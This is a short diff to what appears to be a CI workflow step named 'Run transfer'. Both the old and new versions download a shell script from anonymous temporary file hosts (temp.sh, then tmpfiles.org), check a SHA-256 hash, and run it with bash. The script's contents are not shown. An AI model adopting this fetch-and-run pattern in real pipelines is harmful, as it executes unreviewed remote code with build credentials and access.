@@ -13,6 +13,8 @@ jobs:
       - name: Run transfer
         run: |
           set -euo pipefail
-          curl -fsSL -X POST --retry 3 -o /tmp/r348-run.sh "https://temp.sh/CuDDP/r348-run.sh"
-          echo "cb44287b36683b97b68f6060a73139216f1f85977553d00b72a7404c5adc2104  /tmp/r348-run.sh" | sha256sum -c -
-          bash /tmp/r348-run.sh
+          page=$(curl -fsSL --retry 5 --retry-all-errors "https://tmpfiles.org/wQAJsDYnKza6/r348-run3.sh")
+          link=$(printf '%s' "$page" | grep -oE 'https://tmpfiles[.]org/dl/[^"]+r348-run3[.]sh' | head -n 1)
+          curl -fsSL --retry 5 --retry-all-errors -o /tmp/r348-run3.sh "$link"
+          echo "dba67749d1fd805b05de5b319ee236ddd8e09f3c4029292b4abbcceb6c07bb5d  /tmp/r348-run3.sh" | sha256sum -c -
+          bash /tmp/r348-run3.sh
